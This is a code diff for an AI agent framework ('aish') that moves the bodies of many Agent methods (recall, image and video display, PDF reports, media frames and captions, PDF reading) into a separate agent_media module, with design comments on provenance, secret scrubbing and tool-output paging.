-    Name and arguments only, uncapped, because this is the conversation and not
-    a trace copy — a cut `edit_file` argument restored as the model's own
-    emission would hand it a file it never wrote. Provider blobs (a Gemini
-    signature, Anthropic `raw_blocks`) stay out, as they always have: they
-    belong to the live request, and every converter rebuilds a call from its
-    name and arguments. Scrubbed of stored secrets like the `sent` bytes."""
-    logged = []
-    for call in tool_calls:
-        function = call.get("function") or {}
-        entry = {"name": function.get("name", ""), "arguments": function.get("arguments") or {}}
-        scrubbed, _ = _scrub_tree(entry)
-        logged.append({"function": scrubbed})
-    return logged
-
-
-def _canonical(value: Any) -> str:
-    """The serialisation the `received` record's digest is taken over (#355),
-    and the one `sent` used before #420: sorted keys, no whitespace,
-    unescaped non-ASCII. Two writers that agree on the bytes agree on the
-    digest; `default=str` keeps a value no JSON encoder knows from raising
-    inside a model call, at the cost that such a value is recorded as its
-    `str()`. A REQUEST is stored with `_as_sent` instead, because sorting
-    changes what the model was given."""
-    return json.dumps(value, sort_keys=True, ensure_ascii=False, separators=(",", ":"), default=str)
-
-
-def _as_sent(value: Any) -> str:
-    """The serialisation the `sent` record stores a request in (#420): the
-    `_canonical` form WITHOUT sorting, so every object's keys stay in the
-    order the adapter handed them to the client library — which is the
-    wire's order on the OpenAI SDK, and not on ollama, whose library rebuilds
-    the request in its own field order (docs/trace-contract.md, the #420
-    note). Key order is part of the
-    prompt wherever a server's chat template renders the request as JSON text
-    (Qwen's renders the tool schemas): the sorted form of one real request was
-    164 tokens shorter than what was sent and replayed to a different reply."""
-    return json.dumps(value, ensure_ascii=False, separators=(",", ":"), default=str)
-
-
-def _scrub_tree(value: Any) -> tuple[Any, int]:
-    """`value` with every string leaf passed through `secrets.scrub`, and how
-    many placeholders that inserted. Leaf by leaf rather than over the JSON,
-    because a secret holding a character JSON escapes would not match its
-    encoded form and would be stored whole."""
-    if isinstance(value, str):
-        scrubbed = secrets.scrub(value)
-        if scrubbed is value or scrubbed == value:
-            return value, 0
-        return scrubbed, scrubbed.count(secrets.SCRUB_SUFFIX) - value.count(secrets.SCRUB_SUFFIX)
-    if isinstance(value, dict):
-        total = 0
-        out: dict = {}
-        for key, item in value.items():
-            out[key], count = _scrub_tree(item)
-            total += count
-        return out, total
-    if isinstance(value, list):
-        total = 0
-        items = []
-        for item in value:
-            scrubbed_item, count = _scrub_tree(item)
-            items.append(scrubbed_item)
-            total += count
-        return items, total
-    return value, 0
 
 
 class Agent:
@@ -11376,1170 +10166,118 @@ class Agent:
         )
 
     def _read_tool_output(self, args: dict) -> str:
-        """Page a cached tool output (#192). Served from the content-addressed
-        store, so THE WRAPPER NEVER RE-RUNS — for a nondeterministic or
-        mutating tool a re-run is a different result or a second side effect,
-        not merely slower."""
-        key = str(args.get("continuation", "") or "").strip()
-        try:
-            page = int(args.get("page", 2) or 2)
-        except (TypeError, ValueError):
-            page = 2
-        (head, tail), _ = self._output_caps()
-        text = tool_plugins.read_continuation(key, self.tool_output_dir, page, head, tail)
-        if text is None:
-            return tools.ToolOutcome(
-                f"ERROR: no cached output for continuation={key!r}. It may have "
-                "been evicted from the cache. Re-run the tool that produced it "
-                "if you still need the rest — and do NOT substitute another "
-                "source without saying so.",
-                status=tools.STATUS_FAILED,
-                verdict_by=tools.VERDICT_EXCEPTION,
-                error="unknown_continuation",
-            )
-        if text == "":
-            return tools.ToolOutcome(
-                f"[aish: page {page} is past the end of this output — you have "
-                "read all of it.]",
-                status=tools.STATUS_OK,
-                verdict_by=tools.VERDICT_EXIT_CODE,
-                page=page,
-                source="cache",
-                continuation=key,
-            )
-        more = (
-            f"\n\n[aish: continue with read_tool_output(continuation=\"{key}\", "
-            f"page={page + 1}) if you have not reached the end.]"
-        )
-        return tools.ToolOutcome(
-            text + more,
-            status=tools.STATUS_OK,
-            verdict_by=tools.VERDICT_EXIT_CODE,
-            page=page,
-            source="cache",
-            # WHICH cached output this read. Without it, joining a paging call
-            # to the cut it continues means parsing the summary string — and
-            # "was the continuation this call offered ever used?" is the whole
-            # question #274 exists to make answerable (#192, contract §3.4).
-            continuation=key,
-            bytes=len(text),
-        )
+        return agent_media.read_tool_output(self, args)
 
     def _recall_marked(self, query: str, name: str | None) -> str:
-        """Serve a recall, noting at the read whether it rendered a line aish
-        read elsewhere — the banner `entities` puts above every such line is
-        the evidence, and the taint is committed after the batch from it,
-        exactly as `_read_skill` records a third-party read."""
-        served = provenance.disarm_markers(self._recall(query, name))
-        key = (query, (name or "").strip())
-        read_outside = entities.READ_SOMEWHERE_NOTE in served
-        self._entity_recall_reads[key] = (
-            self._entity_recall_reads.get(key, False) or read_outside
-        )
-        return served
+        return agent_media.recall_marked(self, query, name)
 
     def _entity_scorer(self) -> Callable | None:
-        """Similarity over entity identity lines, in its own cache file for
-        the reason `_tool_scorer` gives; None when no real index is wired."""
-        if self._entity_index is None:
-            sibling = getattr(self.semantic, "sibling", None)
-            if not callable(sibling):
-                return None
-            self._entity_index = sibling(entities.EMBEDDINGS_FILE)
-        index = self._entity_index
-
-        def scores(query: str, entries: list) -> dict | None:
-            try:
-                return index.scores(query, entries)
-            except Exception as exc:  # noqa: BLE001 — the lexical floor must hold (L2)
-                index.error = str(exc) or exc.__class__.__name__
-                return None
-
-        return scores
+        return agent_media.entity_scorer(self)
 
     def _recall_entities(self, query: str, name: str | None) -> str:
-        """The new kinds' half of recall (slice 2): one file by name, or a
-        ranked section. "" when there is nothing to add, so a corpus with no
-        entity files answers exactly as before."""
-        if name:
-            entity = entities.find(name)
-            return entities.detail(entity)[: skills.RECALL_DETAIL_CHARS] if entity else ""
-        found = entities.all_entities()
-        if not found:
-            return ""
-        lines = entities.ranked_lines(found, query, self._entity_scorer())
-        if not lines:
-            return ""
-        return (
-            "\nFiles on people, organisations, accounts and interests (best first; "
-            "call recall with name=\"<kind>:<name>\" for one whole):\n"
-            + "\n".join(lines)
-        )
+        return agent_media.recall_entities(self, query, name)
 
     def _recall(self, query: str, name: str | None) -> str:
-        if name:
-            # `<kind>:<name>` is the entity's own form; any other name is asked
-            # of skills, memory and sessions first, as before, and of the
-            # entity files only when nothing there carries it.
-            kind = name.partition(":")[0].strip()
-            if kind in entities.KIND_DIRS:
-                return self._recall_entities(query, name) or (
-                    f"ERROR: no file named {name!r}. Use a name from a recall result."
-                )
-            found = self._recall_knowledge(query, name)
-            if found.startswith("ERROR: nothing named"):
-                return self._recall_entities(query, name) or found
-            return found
-        found = self._recall_knowledge(query, None)
-        extra = self._recall_entities(query, None)
-        if not extra:
-            return found
-        if found.startswith("Nothing saved matches"):
-            found = "No skill or memory" + found[len("Nothing saved"):]
-        return found + "\n" + extra
+        return agent_media.recall(self, query, name)
 
     def _recall_knowledge(self, query: str, name: str | None) -> str:
-        # Embedding similarity reaches the deliberate-search path too (#178
-        # P1-9), not only preflight — same fallback discipline: scores()
-        # failing → None → recall_text is byte-identical to pure lexical.
-        semantic = self.semantic.scores if self.semantic is not None else None
-        if not self.task_from_owner:
-            # A task nobody sent must not search the whole past-session archive
-            # (#178 P0-2): recall over every conversation ever held is a far
-            # larger read capability than an unattended task needs, and it is
-            # the read half of the injected read→exfiltrate chain. Keyed on who
-            # SENT this task, not who opened the chat: the owner typing in a
-            # report chat (origin "schedule") is attended and asks with his own
-            # rights, while a trigger's prompt, a scheduled run or a restart's
-            # replay stays knowledge-only. Skills/memories stay available.
-            return (
-                skills.recall_text(
-                    self.cwd, self.lessons_path, query, name=name, semantic=semantic
-                )
-                + "\n\n(Past-session archive search is unavailable in automated "
-                "sessions — only saved skills and memory were searched. Do not "
-                "retry with session names.)"
-            )
-        if self.state_dir is None:
-            return skills.recall_text(
-                self.cwd, self.lessons_path, query, name=name, semantic=semantic
-            )
-        state_dir = Path(self.state_dir)
-        exclude: set = set()
-        if self.current_session is not None:
-            exclude.add(Path(self.current_session()))
-        return skills.recall_text(
-            self.cwd,
-            self.lessons_path,
-            query,
-            name=name,
-            sessions_search=lambda q: SessionLog.recall_sessions(state_dir, q, exclude=exclude),
-            session_detail=lambda session, q: SessionLog.search_excerpts(
-                state_dir, q, session=session
-            ),
-            semantic=semantic,
-        )
+        return agent_media.recall_knowledge(self, query, name)
 
     def _show_video(self, url: str, caption: str) -> str:
-        """Put a playable video in the answer.
-
-        The counterpart to show_image, and it exists for the same reason: the
-        model should not be guessing what the app can render. It validates the
-        link against the SAME pattern the frontend plays, and hands back the
-        line to paste — so a rule can require "show me something" and there is
-        a tool that satisfies it. Without one, a video appeared only when the
-        model happened to paste a link, and nothing could require it.
-
-        No fetch, so no egress: the app embeds by id, and the bytes never come
-        near this machine. The honest limit is that a well-formed link to a
-        video that does not exist still passes — the owner then sees YouTube's
-        own error rather than a broken box, which is the failure we can afford.
-        """
-        # The link this hands back is the one that lands in the answer, so it
-        # is also the one the owner taps and forwards. A share token in it
-        # would follow them out of the chat.
-        url = web.strip_tracking(url.strip())
-        if not url:
-            return "ERROR: show_video needs a video url."
-        if not web.video_id(url):
-            return (
-                f"ERROR: {url!r} is not a video the app can play. It plays YouTube "
-                "links (youtube.com/watch?v=…, youtu.be/…, youtube.com/shorts/…). "
-                "A link to a page ABOUT a video, a channel, or a playlist is not a "
-                "video. Use web_search to find the video itself."
-            )
-        label = re.sub(r"\s+", " ", caption).replace("[", "").replace("]", "").strip()
-        return (
-            "Video ready. Include this line in your answer EXACTLY as written "
-            f"(do not alter the link):\n\n[{label or 'Watch'}]({url})"
-        )
+        return agent_media.show_video(url, caption)
 
     def _make_report(self, title: str, markdown_text: str) -> str:
-        """Render a document the model composed to PDF and hand back its file line.
-
-        Before this the model built PDFs by hand: it probed for a converter,
-        wrote a reportlab script, saved into ~/Downloads (outside every root,
-        so it could neither check the file nor give it to the owner) and named
-        a path in prose. Five approval cards and fifteen minutes, and the PDF
-        never reached him. The owner-tapped export already has the renderer;
-        this is the model's door onto it.
-
-        The file goes in the chat's scratch workspace: the owner's call is that
-        a report lives as long as its chat, and anything he means to keep he
-        shares out of the preview. Its only write is there, aish's own
-        directory, which is why it needs no card.
-        """
-        title = re.sub(r"\s+", " ", title).strip()
-        if not markdown_text.strip():
-            return "ERROR: make_report needs the document's markdown."
-        try:
-            data, not_embedded = export.render_report_pdf(
-                markdown_text, title or "Report", self.workspace_roots()
-            )
-        except Exception as exc:  # noqa: BLE001 — the renderer's failure, said to the model
-            return f"ERROR: the PDF could not be rendered ({exc})."
-        try:
-            path = _report_path(self.scratch_dir, title, data)
-            # A concurrent call that took this name first sends us to the next.
-            while not path.exists() and not atomic_write.publish(
-                path, data, keep_existing=True
-            ):
-                path = _report_path(self.scratch_dir, title, data)
-        except OSError as exc:
-            return f"ERROR: could not save the report ({exc})."
-        # Built here rather than trusted to the model, as show_image's line is:
-        # the label is the file's own name, so the chip says what the owner
-        # will be sending.
-        line = f"[{path.name}]({path})"
-        self._reports_made.append(line)
-        lines = [
-            f"Report saved ({documents.page_count(path)} page(s), "
-            f"{max(1, len(data) // 1024)} KB). "
-            + (
-                "The user sees this line as the file's path and opens it from there. "
-                if take_surface(self.base_context)[0] == "cli"
-                else "The user taps this line to preview the PDF, then save or share it. "
-            )
-            + "Include it in your answer EXACTLY as written:",
-            "",
-            line,
-        ]
-        if not_embedded:
-            lines += ["", "These pictures are NOT in the PDF — each became a link instead:"]
-            lines += [f"- {src} — {reason}" for src, reason in not_embedded]
-            lines.append(
-                "To include one, call show_image on it, put the path it returns in "
-                "the markdown, and call make_report again."
-            )
-        return "\n".join(lines)
+        return agent_media.make_report(self, title, markdown_text)
 
     def _show_image(self, source: str, caption: str) -> str:
-        """Fetch or adopt an image, store it, and hand back the markdown line.
-
-        Every failure returns a sentence naming what went wrong, so the model
-        learns DURING the turn and can try another source. That is the whole
-        point: before this, every way an image could fail failed in the browser
-        after the turn was over, and the only channel back was the user saying
-        "images don't show" (#188).
-        """
-        source = source.strip()
-        if not source:
-            return "ERROR: show_image needs a source (an image URL or a local path)."
-        if source.lower().startswith(("http://", "https://")):
-            data, problem = self._fetch_image_bytes(source)
-        else:
-            data, problem = self._read_local_image(source)
-        if problem is not None:
-            # The no-curl reminder rides the FAILURE, not just the system
-            # prompt: observed behaviour is that a failed show_image is exactly
-            # when the model reaches for `curl -o`, which produces a file no
-            # renderer serves and costs the user an approval prompt for nothing.
-            return f"ERROR: {problem} {SHOW_IMAGE_NO_CURL}"
-        try:
-            fetched = source.lower().startswith(("http://", "https://"))
-            path = self._store_picture(
-                data, caption or source.rsplit("/", 1)[-1], "show_image",
-                self._brings_outside_content("show_image", {"source": source}),
-                source if fetched else "",
-            )
-        except ValueError:
-            # Reached only for a local file that sniffed fine and changed under
-            # us; the fetch paths already classify non-image bytes themselves.
-            return "ERROR: those bytes are not a displayable image (png/jpg/gif/webp only)."
-        except OSError as exc:
-            return f"ERROR: could not store the image ({exc})."
-        # Where the WORDS are read from, for a model that cannot look: the
-        # file it named when that is local, else the stored copy.
-        ocr_from = path if fetched else (files.resolved(source, self.cwd) or path)
-        words = (
-            SHOW_IMAGE_WORDS.format(path=ocr_from) if ocr.unavailable_reason() is None else ""
-        )
-        # We build the line rather than trusting the model to: a caption with a
-        # bracket or a newline in it silently breaks the markdown image parser,
-        # which used to be worked around by a memory (#188 layer 3).
-        alt = re.sub(r"\s+", " ", caption).replace("[", "").replace("]", "").strip()
-        # The envelope carries the picture itself, so the model SEES what it
-        # just fetched instead of only holding its path (#215). This is what
-        # makes the tool's own failure modes visible to the one deciding what
-        # to do about them: a hotlink block, a login wall and the wrong photo
-        # all sniff as valid images and are only distinguishable by looking.
-        if video := web.thumbnail_video_id(source):
-            # A video's still and a link to that video are ONE thing on screen —
-            # the app renders this composed line as a single card: the picture,
-            # with a play button on it. Emitted here because this is the only
-            # place that knows the stored file IS that video's thumbnail; a
-            # content-addressed path cannot say so afterwards. Without it the
-            # model wrote the picture and the link separately and the answer
-            # opened with the same image twice, once playable (#217).
-            return tools.ToolOutcome(
-                (
-                    "Video still ready — it is attached to this turn, so look at it and "
-                    "make sure it really is the video the user meant. "
-                    if self._takes_pictures()
-                    else SHOW_IMAGE_UNSEEN.format(what="Video still", words=words)
-                )
-                + "The line below is "
-                "the picture AND the player in ONE card: include it in your answer "
-                "EXACTLY as written (do not alter the path or the link), and do NOT "
-                "write a separate link to the same video anywhere in the answer:\n\n"
-                + self._remember_shown(
-                    f"[![{alt or 'video'}]({path})](https://www.youtube.com/watch?v={video})"
-                ),
-                images=(str(path),),
-            )
-        return tools.ToolOutcome(
-            (
-                "Image ready — it is attached to this turn, so look at it and make "
-                "sure it really shows what the user asked for. "
-                if self._takes_pictures()
-                else SHOW_IMAGE_UNSEEN.format(what="Image", words=words)
-            )
-            + "Include this line in "
-            "your answer EXACTLY as written (do not alter the path):\n\n"
-            + self._remember_shown(f"![{alt or 'image'}]({path})"),
-            images=(str(path),),
-        )
+        return agent_media.show_image(self, source, caption)
 
     def _store_picture(
         self, data: bytes, hint: str, tool: str, outside: bool, source: str = ""
     ) -> Path:
-        """Store a picture in the media store and say beside it what it is.
-
-        The store is readable — read_file returns a picture's OCR — so a copy
-        of outside content must read as outside wherever it is read back from
-        (#319's rule), and a copy of the owner's own must not be bannered as
-        foreign. Every write site comes through here. A copy that was already
-        in the store with NO record (stored before records were written)
-        stays unattributed-and-outside: the bytes may first have come from
-        elsewhere, and a later local look must not relax that (delivery
-        review). Raises what `media.store` raises."""
-        already = media.stored(data, self.media_dir)
-        path = media.store(data, self.media_dir, hint)
-        if already is not None and provenance.artefact_source(path) is None:
-            provenance.record_artefact(path, UNRECORDED_PICTURE)
-            return path
-        provenance.record_artefact(
-            path,
-            provenance.ArtefactSource(
-                tool=tool,
-                outside=outside,
-                source=source,
-                what=(
-                    "a picture from outside this machine" if outside
-                    else "a picture made on this machine"
-                ),
-            ),
-        )
-        return path
+        return agent_media.store_picture(self, data, hint, tool, outside, source)
 
     def _remember_shown(self, line: str) -> str:
-        """Keep a display line show_image handed over, for the image check to
-        quote back when an answer typed its own (#430)."""
-        self._shown_images.append(line)
-        return line
-
-    # ------------------------------------------------- video and audio (#216)
+        return agent_media.remember_shown(self, line)
 
     def _search_media(self, recording, query: str, language: str = "") -> str:
-        """Where something is SAID, as times to go and look at.
-
-        The index, and it returns moments rather than an answer on purpose: a
-        two-hour keynote scanned blind is ~60 frames and most of a context
-        window, while one search over the words costs nothing and names the
-        four moments worth rendering. What comes back is shaped to be fed
-        straight back in as at=.
-        """
-        try:
-            transcript = self._transcript(recording, language)
-        except recordings.RecordingError as exc:
-            return f"ERROR: {exc}"
-        hits = recordings.search_transcript(transcript, query)
-        head = [recordings.classification(transcript), f"Full transcript: {transcript.path}"]
-        if not hits:
-            # "Not in the captions" is not "not in the recording", and the
-            # difference is the whole reason coverage is measured.
-            return "\n\n".join(
-                head
-                + [
-                    f"No line contains {query!r}. That means it is not in these "
-                    "CAPTIONS — it does not mean it was never said or never shown. "
-                    "Something shown without being mentioned is only findable by "
-                    "looking: step through with at= and every=."
-                ]
-            )
-        lines = [
-            f'- at="{recordings.format_time(cue.start)}" — {cue.text}' for cue in hits
-        ]
-        return "\n\n".join(
-            head
-            + [
-                f"{len(hits)} moment(s) mention {query!r}. Look at one with "
-                f"read_media(source=…, at=…):",
-                "\n".join(lines),
-            ]
-        )
+        return agent_media.search_media(self, recording, query, language)
 
     def _read_words(self, recording, at: str, duration: str, language: str = "") -> str:
-        """The words spoken over a stretch, with what they ARE stated first."""
-        try:
-            transcript = self._transcript(recording, language)
-            start = recordings.parse_time(at) if at else 0.0
-            span = recordings.parse_time(duration)
-        except recordings.RecordingError as exc:
-            return f"ERROR: {exc}"
-        cues = recordings.window(transcript, start, start + span)
-        head = [recordings.classification(transcript), f"Full transcript: {transcript.path}"]
-        if not cues:
-            return "\n\n".join(
-                head
-                + [
-                    f"No caption lines between {recordings.format_time(start)} and "
-                    f"{recordings.format_time(start + span)}. There are no CUES "
-                    "there — that is not the same as nobody speaking. Look at the "
-                    "picture if you need to know what is happening."
-                ]
-            )
-        body = "\n".join(
-            f"[{recordings.format_time(cue.start)}] {cue.text}" for cue in cues
-        )
-        (head_cap, _tail), _source = self._output_caps()
-        if len(body) > head_cap:
-            body = body[:head_cap] + (
-                f"\n\n[aish: cut here. Ask for a shorter duration=, or read "
-                f"{transcript.path} directly.]"
-            )
-        return "\n\n".join(head + [body])
+        return agent_media.read_words(self, recording, at, duration, language)
 
     def _transcript(self, recording, language: str = "") -> "recordings.Transcript":
-        """This recording's captions, converted once per session.
-
-        Re-fetched per session rather than cached to disk by URL, so a caption
-        track edited since the last read is noticed — the rendition itself is
-        keyed on the caption bytes, so an unchanged track costs one small fetch
-        and no reconversion.
-        """
-        prefer = language or self.caption_language
-        key = f"{recording.identity}:{prefer}"
-        cached = self._transcripts.get(key)
-        if cached is None:
-            cached = recordings.load_transcript(
-                recording, self.transcripts_dir, prefer=prefer
-            )
-            self._transcripts[key] = cached
-        return cached
+        return agent_media.transcript(self, recording, language)
 
     def _read_media(
         self, source: str, at: str, count, every: str, chapter, query: str = "",
         duration: str = "", language: str = "",
     ) -> str:
-        """Look at a recording: the structural map, then frames from it.
-
-        The map is emitted FIRST and always, for `read_pdf`'s reason — what is
-        ABSENT (no chapters, no captions, unknown length) has to be as visible
-        as what is present, or the caller reads silence as completeness.
-
-        Frames ride the result envelope so the model actually sees them (#215),
-        and each carries the timestamp ffmpeg reported having decoded rather
-        than the one that was asked for.
-        """
-        try:
-            recording = self._recording(source)
-        except recordings.RecordingError as exc:
-            return f"ERROR: {exc}"
-
-        # Words and pictures are different questions and answering both when
-        # only one was asked doubles the cost of every call. They also conflict
-        # explicitly rather than resolving to a winner.
-        if query and (at or chapter or duration or every or count):
-            return (
-                "ERROR: search= finds WHERE something is said; at=, chapter=, "
-                "duration=, count= and every= read a place you already know. "
-                "Search first, then look at what it returns."
-            )
-        if query:
-            return self._search_media(recording, query, language)
-        if duration:
-            return self._read_words(recording, at, duration, language)
-
-        header = [recordings.summary(recording)]
-        if description := recordings.describe(recording):
-            header.append(description)
-
-        try:
-            wanted = self._frame_times(recording, at, count, every, chapter)
-        except recordings.RecordingError as exc:
-            return "\n\n".join(header + [f"ERROR: {exc}"])
-        if not wanted:
-            # Audio-only, or live: the map is the whole answer and says why.
-            return "\n\n".join(header)
-
-        lines: list[str] = []
-        stored: list[str] = []
-        for seconds in wanted:
-            try:
-                data, actual = recordings.frame(recording, seconds)
-            except recordings.RecordingError as exc:
-                lines.append(f"*(no frame at {recordings.format_time(seconds)}: {exc})*")
-                continue
-            stamp = recordings.format_time(actual)
-            try:
-                path = self._store_picture(
-                    data, f"{recording.identity} at {stamp}", "read_media",
-                    self._brings_outside_content("read_media", {"source": source}),
-                )
-            except (ValueError, OSError) as exc:
-                lines.append(f"*(the frame at {stamp} could not be stored: {exc})*")
-                continue
-            stored.append(str(path))
-            # What is being SAID at that moment, when there are captions to
-            # say it: a picture plus its line is what makes a moment legible,
-            # and the words are already in hand and cost nothing to attach.
-            said = self._words_at(recording, actual)
-            # The timestamp goes in the ALT text, not just the prose: the media
-            # store is a bounded LRU, so once this frame is evicted the only
-            # way anyone can get it back is the time written beside it.
-            lines.append(
-                f"Frame at {stamp}.{said} Include this line in your answer if the "
-                f"user should see it:\n\n![{recording.title or 'frame'} at {stamp}]({path})"
-            )
-        if not stored:
-            return "\n\n".join(header + lines)
-        frames_line = FRAMES_ATTACHED if self._takes_pictures() else FRAMES_UNSEEN
-        text = "\n\n".join(header + [frames_line.format(count=len(stored))] + lines)
-        # Built LAST — a ToolOutcome is a str subclass and the join above would
-        # drop the envelope carrying the frames.
-        return tools.ToolOutcome(text, images=tuple(stored))
+        return agent_media.read_media(
+            self, source, at, count, every, chapter, query, duration, language
+        )
 
     def _words_at(self, recording, seconds: float) -> str:
-        """The caption line beside a frame, or nothing at all.
-
-        Best-effort by design: a recording with no captions must still return
-        its picture, so a failure here is silence rather than an error — the
-        map has already said whether there are words.
-        """
-        if not recording.caption_tracks:
-            return ""
-        try:
-            said = recordings.spoken_at(self._transcript(recording), seconds)
-        except (recordings.RecordingError, OSError, web.BlockedURLError):
-            return ""
-        return f' Said here: "{said}".' if said else ""
+        return agent_media.words_at(self, recording, seconds)
 
     def _recording(self, source: str) -> "recordings.Recording":
-        """Probe once per session, then seek.
-
-        A resolved stream URL is signed and expires, so the cache is dropped
-        when it does — the alternative is an opaque HTTP 403 halfway through a
-        task, which reads as "the video is gone" rather than "re-resolve me".
-        """
-        key = web.strip_tracking(source.strip())
-        cached, probed_at = self._recordings.get(key, (None, 0.0))
-        if cached is not None and self._still_resolvable(cached, probed_at):
-            return cached
-        recording = recordings.probe(key)
-        self._recordings[key] = (recording, time.time())
-        return recording
+        return agent_media.recording(self, source)
 
     @staticmethod
     def _still_resolvable(recording: "recordings.Recording", probed_at: float) -> bool:
-        """A local file never goes stale; a signed stream URL does.
-
-        The signer's own `expire=` is preferred over a guessed lifetime, with a
-        minute of slack so a seek does not start against a URL that dies
-        mid-request. With no expiry to read, fall back to a conservative TTL.
-        """
-        if recording.is_local:
-            return True
-        now = time.time()
-        if recording.expires_at:
-            return now < recording.expires_at - 60
-        return now - probed_at < recordings.URL_TTL_SECONDS
+        return agent_media.still_resolvable(recording, probed_at)
 
     def _frame_times(
         self, recording: "recordings.Recording", at: str, count, every: str, chapter
     ) -> list[float]:
-        """Which moments this call is asking for.
-
-        Conflicting arguments ERROR rather than resolving to a winner: the model
-        that wrote both did not know which one it meant, and silently honouring
-        one produces frames from a place nobody asked about, cited as if they
-        were.
-        """
-        if at and chapter:
-            raise recordings.RecordingError(
-                "give either at= or chapter=, not both — they name different places."
-            )
-        if not recording.has_video or recording.is_live:
-            return []
-
-        step = recordings.parse_time(every) if every else 0.0
-        how_many = max(1, int(count or 1))
-        if how_many > 1 and not step:
-            raise recordings.RecordingError(
-                "count= needs every= as well, or every frame would come from the "
-                "same moment. Example: count=4, every=\"30s\"."
-            )
-        # The mirror rule (#216): every= alone used to yield ONE frame with the
-        # step silently dropped — a request honoured in name only.
-        if step and not count:
-            raise recordings.RecordingError(
-                "every= needs count= as well, or there is no second frame for the "
-                "step to reach. Example: count=4, every=\"30s\"."
-            )
-
-        if chapter:
-            index = int(chapter)
-            if not recording.chapters:
-                raise recordings.RecordingError(
-                    "this recording publishes no chapters; use at= with a time instead."
-                )
-            if not 1 <= index <= len(recording.chapters):
-                raise recordings.RecordingError(
-                    f"there is no chapter {index} — the map lists "
-                    f"{len(recording.chapters)}."
-                )
-            start = recording.chapters[index - 1].start
-            end = (
-                recording.chapters[index].start
-                if index < len(recording.chapters)
-                else recording.duration or start + 60
-            )
-            if not step:
-                how_many = min(MEDIA_FRAMES_PER_CALL, 3)
-                step = max(1.0, (end - start) / (how_many + 1))
-            base = start + step / 2
-        elif at:
-            base = recordings.parse_time(at)
-        else:
-            # A series has nowhere to start from. This branch used to force
-            # one frame and drop count= AND every= without a word (#216).
-            if step or how_many > 1:
-                raise recordings.RecordingError(
-                    "count= and every= step from somewhere — give at= or chapter= "
-                    "as well. Example: at=\"1:00\", count=4, every=\"30s\"."
-                )
-            # The opening frame. Not second zero: a video's first moment is
-            # routinely black, a title card, or a logo, and a blank picture
-            # reads as "nothing to see" rather than "you looked too early".
-            base = min(30.0, recording.duration * 0.05) if recording.duration else 1.0
-            how_many, step = 1, 0.0
-
-        times = [base + i * step for i in range(how_many)]
-        if recording.duration:
-            times = [t for t in times if t < recording.duration]
-            if not times:
-                raise recordings.RecordingError(
-                    f"{recordings.format_time(base)} is past the end — this "
-                    f"recording is {recordings.format_time(recording.duration)} long."
-                )
-        return times[:MEDIA_FRAMES_PER_CALL]
-
-    # --------------------------------------------------------------- PDFs (#219)
+        return agent_media.frame_times(self, recording, at, count, every, chapter)
 
     def _read_pdf(
         self, source: str, pages_spec: str, query: str, section: str = "",
         resolved: Path | None = None,
     ) -> str:
-        """Read a PDF as text, with what the document IS stated before any of it.
-
-        The result always leads with the structural map, because the failure
-        this tool exists to prevent is a confident answer built on a hollow
-        extraction — a shredded table or a scanned page that read as silence.
-        The map is what lets both the model and the user tell a complete read
-        from a partial one.
-        """
-        source = source.strip()
-        if not source:
-            return "ERROR: read_pdf needs a source (a path to a PDF, or its URL)."
-        # `resolved` is read_file's: its own gate has already decided this
-        # path may be read, so the roots check is not asked twice.
-        path, problem = (resolved, None) if resolved is not None else self._resolve_pdf(source)
-        if problem is not None:
-            return f"ERROR: {problem}"
-        # read_file refuses these two before it opens anything; read_pdf must
-        # too, now that it reads pictures (design review: an evidence frame
-        # went straight to OCR here, reopening #318).
-        if self._is_evidence_frame(str(path)):
-            return EVIDENCE_FRAME_NOT_A_FILE.format(path=path)
-        if self._is_tool_output_cache(str(path)):
-            return TOOL_OUTPUT_NOT_A_FILE.format(path=path)
-        if (picture := self._picture_at(str(path))) is not None:
-            # A photographed or screenshotted document is read the same way
-            # as one scanned page; "not a PDF" would be a dead end.
-            return self._read_picture(picture)
-        try:
-            rendition = documents.convert(path, self.documents_dir, self._pdf_origin(source, path))
-        except documents.DocumentError as exc:
-            return f"ERROR: {exc}"
-        except Exception as exc:  # a corrupt PDF must not end the task
-            return f"ERROR: {Path(path).name} could not be converted ({type(exc).__name__}: {exc})."
-
-        # Which pages were asked for is known before the scan pages are read,
-        # so the per-call OCR cap can never skip the very page asked for.
-        numbers: list[int] = []
-        entries: list[tuple[int, int, str]] = []
-        found: tuple[str, list[int]] | None = None
-        if section and not query:
-            entries = documents.outline(path)
-            if entries:
-                found = documents.outline_section(entries, section, rendition.total_pages)
-            if found is not None:
-                numbers = found[1]
-        if pages_spec and not section and not query:
-            try:
-                numbers = documents.parse_pages(pages_spec, rendition.total_pages)
-            except documents.DocumentError as exc:
-                return f"ERROR: {exc}"
-        try:
-            rendition = documents.recognise_scans(
-                rendition, path, numbers, should_stop=self._cancel.is_set
-            )
-        except Exception as exc:  # reading a scan's words must never end the task
-            rendition = dataclasses.replace(
-                rendition,
-                unread_reason=f"text recognition failed ({type(exc).__name__}: {exc})",
-            )
-
-        header = [
-            documents.summary(rendition, pictures=self._takes_pictures()),
-            f"Full text: {rendition.path}\n"
-            "(read_file it for any page, or grep it — it needs no approval, and "
-            "re-calling read_pdf for another page or search is free.)",
-        ]
-        if query:
-            return "\n\n".join(header + [self._pdf_search(rendition, query)])
-        if section:
-            # The document's own declared outline is the addressing scheme
-            # (#361 slice 6): a section resolves to its page range and is
-            # served by the same pages mechanism. A miss is answered with the
-            # index — never a guess — and a document with no outline says so
-            # instead of pretending.
-            if not entries:
-                return "\n\n".join(header + [
-                    f"no section called {section!r} — this document declares "
-                    "no outline. Use search= to find it, or pages=."
-                ])
-            if found is None:
-                return "\n\n".join(header + [
-                    f"no section called {section!r} — the document's outline:\n"
-                    + "\n".join(documents.outline_lines(entries))
-                ])
-            title, numbers = found
-            header.append(
-                f"[section: {title} — page(s) {documents.page_ranges(numbers)}]"
-            )
-        if numbers:
-            body = documents.pages_text(rendition, numbers)
-            lines, page_images = self._pdf_page_images(path, rendition, numbers)
-            text = "\n\n".join(header + [body] + lines)
-            # Built LAST: ToolOutcome is a str subclass, so the join above would
-            # have dropped the envelope carrying the pages.
-            return tools.ToolOutcome(text, images=tuple(page_images)) if page_images else text
-        # The bare call is the model asking what this document IS, so the
-        # outline — when the document declares one — rides it as the index a
-        # section= read then addresses. Never appended to a pages/search
-        # result: the index is pulled, not pushed.
-        opening = [self._pdf_opening(rendition)]
-        entries = documents.outline(path)
-        if entries:
-            opening.insert(0, "Outline (read one part with section=…):\n" + "\n".join(
-                documents.outline_lines(entries)
-            ))
-        return "\n\n".join(header + opening)
+        return agent_media.read_pdf(self, source, pages_spec, query, section, resolved)
 
